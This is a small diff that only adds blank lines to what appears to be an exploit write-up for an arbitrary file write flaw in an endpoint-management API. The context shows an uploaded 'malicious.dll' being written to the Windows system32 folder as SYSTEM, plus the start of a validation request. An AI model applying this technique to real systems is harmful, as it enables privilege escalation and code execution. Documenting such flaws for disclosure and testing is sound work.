@@ -49,6 +49,7 @@ Content-Type: application/octet-stream
 ```
 
 Response:
+
 ```json
 {"fileID": 29, "fileName": "malicious.dll", "fileStatus": "uploaded"}
 ```
@@ -80,6 +81,7 @@ Result: `malicious.dll` written to `C:\windows\system32\` as `NT AUTHORITY\SYSTE
 ## Validation
 
 Confirm AFW without payload — write benign text to readable path:
+
 ```http
 POST /emsapi/osdeployer/applications HTTP/1.1
 Content-Type: application/json
